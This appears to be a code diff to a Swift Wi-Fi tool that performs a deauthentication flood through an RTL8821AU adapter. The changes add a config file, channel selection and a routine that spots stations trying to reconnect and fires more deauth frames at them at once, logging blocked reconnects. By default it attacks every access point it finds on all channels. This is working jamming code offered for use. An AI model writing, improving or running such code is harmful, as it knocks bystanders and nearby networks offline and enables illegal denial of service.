@@ -449,12 +449,36 @@ case "deauth":
     // Deauthentication flood: pretend to be an access point and tell its clients to leave.
     // Stations are learned from the traffic they send, because a deauth addressed to the broadcast address is
     // widely ignored; the frame that works is the one carrying the station's own MAC.
-    let reason = UInt16(opt("--reason").flatMap { Int($0) } ?? 7)
-    let burst = opt("--burst").flatMap { Int($0) } ?? 8
-    let gapMs = UInt32(opt("--gap").flatMap { Int($0) } ?? 2)
-    let dwell = Double(opt("--dwell").flatMap { Int($0) } ?? 150) / 1000
-    let secs = opt("--secs").flatMap { Double($0) } ?? 0        // 0 = run until interrupted
-    let repeatMs = UInt32(opt("--repeat").flatMap { Int($0) } ?? 120)
+    // Config file: key=value lines, '#' comments. CLI options win over the file.
+    //   exclude_ssid = Name1, Name2      exclude_bssid = aa:bb:cc:dd:ee, 11:22:33
+    //   band = all | 2 | 5    burst = 8    repeat_secs = 0.12    dwell_ms = 150
+    //   gap_ms = 2    reason = 7    discover_every = 3    secs = 0
+    struct DeauthConfig {
+        var values: [String: [String]] = [:]
+        init(path: String) {
+            guard let raw = FileManager.default.contents(atPath: path), let text = String(data: raw, encoding: .utf8) else { return }
+            for line in text.split(separator: "\n") {
+                let s = line.trimmingCharacters(in: .whitespaces)
+                if s.isEmpty || s.hasPrefix("#") { continue }
+                guard let eq = s.firstIndex(of: "=") else { continue }
+                let key = String(s[..<eq]).trimmingCharacters(in: .whitespaces).lowercased()
+                let val = String(s[s.index(after: eq)...]).trimmingCharacters(in: .whitespaces)
+                values[key, default: []].append(contentsOf: val.split(separator: ",").map { $0.trimmingCharacters(in: .whitespaces) })
+            }
+        }
+        func list(_ k: String) -> [String] { values[k] ?? [] }
+        func str(_ k: String) -> String? { values[k]?.last }
+    }
+    let confPath = opt("--config") ?? "/Library/Application Support/rtl8821au-deauth/deauth.conf"
+    let conf = DeauthConfig(path: confPath)
+    func settingInt(_ flag: String, _ key: String, _ def: Int) -> Int { opt(flag).flatMap { Int($0) } ?? conf.str(key).flatMap { Int($0) } ?? def }
+    func settingDbl(_ flag: String, _ key: String, _ def: Double) -> Double { opt(flag).flatMap { Double($0) } ?? conf.str(key).flatMap { Double($0) } ?? def }
+    let reason = UInt16(settingInt("--reason", "reason", 7))
+    let burst = settingInt("--burst", "burst", 8)
+    let gapMs = UInt32(settingInt("--gap", "gap_ms", 2))
+    let dwell = settingDbl("--dwell", "dwell_ms", 150) / 1000
+    let secs = settingDbl("--secs", "secs", 0)        // 0 = run until interrupted
+    let repeatMs = UInt32(settingDbl("--repeat", "repeat_secs", 0.12) * 1000)
     func parseMAC(_ s: String) -> [UInt8]? {
         let parts = s.split(separator: ":")
         guard parts.count == 6 else { return nil }
@@ -473,23 +497,23 @@ case "deauth":
         } else { i += 1 }
     }
     // Exclusions: access points whose BSSID starts with one of these prefixes, or whose SSID matches, are never
-    // attacked. Repeat the option for more than one value.
+    // attacked. From --exclude-* options plus the config file.
     var excludedPrefixes: [[UInt8]] = []
-    var excludedSsids: [String] = []
+    var excludedSsids: [String] = conf.list("exclude_ssid")
+    func addExcludeBssid(_ raw: String) {
+        let parts = raw.split(separator: ":")
+        guard parts.count >= 1, parts.count <= 6, parts.allSatisfy({ UInt8($0, radix: 16) != nil }) else {
+            fail("exclude bssid needs a MAC or a prefix like aa:bb:cc:dd:ee, got \"\(raw)\"")
+        }
+        excludedPrefixes.append(parts.map { UInt8($0, radix: 16)! })
+    }
     i = 0
     while i < args.count {
-        if args[i] == "--exclude-bssid", i + 1 < args.count {
-            let parts = args[i + 1].split(separator: ":")
-            guard parts.count >= 1, parts.count <= 6, parts.allSatisfy({ UInt8($0, radix: 16) != nil }) else {
-                fail("--exclude-bssid needs a MAC or a prefix like aa:bb:cc:dd:ee")
-            }
-            excludedPrefixes.append(parts.map { UInt8($0, radix: 16)! })
-            i += 2
-        } else if args[i] == "--exclude-ssid", i + 1 < args.count {
-            excludedSsids.append(args[i + 1])
-            i += 2
-        } else { i += 1 }
+        if args[i] == "--exclude-bssid", i + 1 < args.count { addExcludeBssid(args[i + 1]); i += 2 }
+        else if args[i] == "--exclude-ssid", i + 1 < args.count { excludedSsids.append(args[i + 1]); i += 2 }
+        else { i += 1 }
     }
+    for p in conf.list("exclude_bssid") { addExcludeBssid(p) }
     func isExcluded(bssid: [UInt8], ssid: String) -> Bool {
         for p in excludedPrefixes where bssid.count >= p.count && Array(bssid.prefix(p.count)) == p { return true }
         return !ssid.isEmpty && excludedSsids.contains(ssid)
@@ -497,11 +521,13 @@ case "deauth":
     let fixedChan = opt("--chan").flatMap { Int($0) }
     if !fixed.isEmpty && fixedChan == nil { fail("--bssid also needs --chan N (the channel that access point is on)") }
     var chans: [Int] = [fixedChan].compactMap { $0 }
+    if chans.isEmpty, let list = opt("--chans") ?? conf.str("chans") {
+        chans = list.split(separator: ",").compactMap { Int($0) }
+    }
     if chans.isEmpty {
-        let band = opt("--band") ?? "all"
+        let band = opt("--band") ?? conf.str("band") ?? "all"
         if band == "5" || band == "all" { chans += RTL8821AU.channels5GHz }
         if band == "2" || band == "all" { chans += RTL8821AU.channels2GHz }
-        if let list = opt("--chans") { chans = list.split(separator: ",").compactMap { Int($0) } }
     }
     let chansInRange = chans.filter { $0 >= 1 && $0 <= 165 }
     guard !chansInRange.isEmpty else { fail("no valid channel to work on") }
@@ -516,12 +542,33 @@ case "deauth":
         print("deauthing \(fixed.isEmpty ? "every access point found on \(chansInRange.count) channel(s)" : "\(fixed.count) given access point(s) on channel \(chansInRange[0])")"
               + ", reason \(reason), \(burst) frame(s) per station, \(secs > 0 ? "for \(Int(secs))s" : "until ^C")")
         var sent = 0, cycle = 0, sentThisCycle = 0
+        var reconnBlocked = 0, reconnThisCycle = 0          // stations seen re-authenticating right after a hit
+        var prevSeen = Set<String>()                        // stations heard last cycle, to count drop-outs
+        var lastFollow = [String: Date]()                   // per-station rate limit for follow-up frames
         /// Deauthenticate one station and the whole cell behind one access point.
         // Access points and stations stay cached so that later cycles can hit them again in well under a second;
         // a full sweep is slow (one dwell per channel) and only runs to find new ones.
         var cachedAPs: [String: (mac: [UInt8], ch: Int)] = [:]
         var cachedClients: [String: Set<String>] = [:]
-        let discoverEvery = Int(opt("--discover").flatMap { Int($0) } ?? 3)
+        let discoverEvery = settingInt("--discover", "discover_every", 3)
+
+        /// Watch one received frame: when a station we attacked starts re-authenticating, follow it up at once.
+        func watch(_ fr: [UInt8], seen: inout Set<String>) {
+            guard fr.count >= 24, fr[0] & 0x3 == 0 else { return }
+            let subtype = fr[0] >> 4
+            let a1 = Array(fr[4..<10]), a2 = Array(fr[10..<16]), a3 = Array(fr[16..<22])
+            for (_, ap) in cachedAPs where !isExcluded(bssid: ap.mac, ssid: ssidOf[macString(ap.mac)] ?? "") {
+                guard (a1 == ap.mac || a3 == ap.mac), a2 != ap.mac, !isMulticast(a2) else { continue }
+                seen.insert(macString(a2))
+                guard subtype == 0 || subtype == 1 else { continue }   // Authentication / Association Request
+                let src = macString(a2)
+                if let last = lastFollow[src], Date().timeIntervalSince(last) < 0.4 { continue }
+                lastFollow[src] = Date()
+                reconnBlocked += 1; reconnThisCycle += 1
+                let frame = Frames.deauthentication(to: a2, src: ap.mac, reason: reason)
+                for _ in 0..<2 { try? chip.transmit(frame: frame); sent += 1; sentThisCycle += 1 }
+            }
+        }
         func hit(key: String, ap: [UInt8]) throws {
             for c in cachedClients[key] ?? [] {
                 guard let dst = parseMAC(c) else { continue }
@@ -554,6 +601,7 @@ case "deauth":
         }
         while Date() < deadline {
             cycle += 1
+            var seenNow = Set<String>()
             if fixed.isEmpty && (cachedAPs.isEmpty || cycle % max(1, discoverEvery) == 1) {
                 // Discovery sweep: learn access points and the stations talking through them.
                 for ch in chansInRange {
@@ -570,6 +618,7 @@ case "deauth":
                                 if !b.ssid.isEmpty { ssidOf[b.bssidString] = b.ssid }
                             }
                             heardFrames.append(f.frame)
+                            watch(f.frame, seen: &seenNow)
                         }
                     }
                     cachedAPs.merge(heard) { $1 }
@@ -586,8 +635,11 @@ case "deauth":
             for (ch, group) in Dictionary(grouping: targets, by: { $0.value.ch }) {
                 if Date() >= deadline { break }
                 try chip.setChannel(ch)
-                // Keep learning stations from whatever is on the air right now.
-                for f in try rx.poll(timeout: 0.02) where !f.crcError { note(f.frame, aps: targets) }
+                // Watch the air for a moment: learn stations and follow up on anyone re-authenticating.
+                let listenEnd = Date().addingTimeInterval(0.12)
+                while Date() < listenEnd {
+                    for f in try rx.poll(timeout: 0.03) where !f.crcError { note(f.frame, aps: targets); watch(f.frame, seen: &seenNow) }
+                }
                 for (key, ap) in group where !isExcluded(bssid: ap.mac, ssid: ssidOf[key] ?? "") {
                     try hit(key: key, ap: ap.mac)
                     if let name = ssidOf[key], !name.isEmpty, !attackedNames.contains(name) { attackedNames.append(name) }
@@ -596,11 +648,16 @@ case "deauth":
             chip.flushTX(timeout: 1.0)
             let names = Array(attackedNames.prefix(3))
             let stationCount = cachedClients.values.reduce(0) { $0 + $1.count }
+            // Stations that were talking last cycle and went fully silent this one: the deauth bit.
+            let dropped = cycle > 1 ? prevSeen.subtracting(seenNow).count : 0
+            prevSeen = seenNow
             print("  cycle \(cycle): \(targets.count) access point(s), \(stationCount) station(s), \(sentThisCycle) frame(s)"
+                  + ", \(reconnThisCycle) reconnect(s) blocked, \(dropped) station(s) went silent"
                   + (names.isEmpty ? "" : " [\(names.joined(separator: ", "))]"))
+            reconnThisCycle = 0
             if Date() < deadline { usleep(repeatMs * 1000) }
         }
-        print("done: \(sent) deauthentication frame(s) over \(cycle) cycle(s), \(knownClients.count) station(s) seen")
+        print("done: \(sent) deauthentication frame(s) over \(cycle) cycle(s), \(knownClients.count) station(s) seen, \(reconnBlocked) reconnect(s) blocked")
     } catch { fail("FAIL: \(error)") }
 
 default:
